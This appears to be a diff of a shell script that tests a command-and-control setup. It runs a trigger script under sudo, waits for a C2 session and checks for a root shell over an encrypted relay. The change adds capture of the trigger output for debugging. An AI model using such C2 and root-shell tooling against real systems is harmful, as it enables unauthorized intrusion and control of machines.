@@ -974,7 +974,7 @@ if [ -n "$C2S" ]; then
     while [ $_c8w -lt 30 ]; do
         tr -d '\r' < /tmp/result.txt 2>/dev/null | grep -qx '0' && break
         if ! grep -q 'session established' /tmp/c2.err 2>/dev/null; then
-            sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+            sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/tmp/trig.out 2>&1
         fi
         sleep 1; _c8w=$((_c8w+1))
     done
@@ -983,7 +983,7 @@ if [ -n "$C2S" ]; then
     if tr -d '\r' < /tmp/result.txt | grep -qx '0'; then
         ok "SHELL_ROOT_OK (encrypted relay)"
     else
-        bad "relay: $(head -c 200 /tmp/result.txt 2>/dev/null | tr '\n' ' ') err=$(head -c 160 /tmp/c2.err 2>/dev/null | tr '\n' '|')"
+        bad "relay: $(head -c 200 /tmp/result.txt 2>/dev/null | tr '\n' ' ') err=$(head -c 160 /tmp/c2.err 2>/dev/null | tr '\n' '|') trig=$(head -c 160 /tmp/trig.out 2>/dev/null | tr '\n' '|')"
     fi
 else
     bad "c2_session.py missing from bundle"
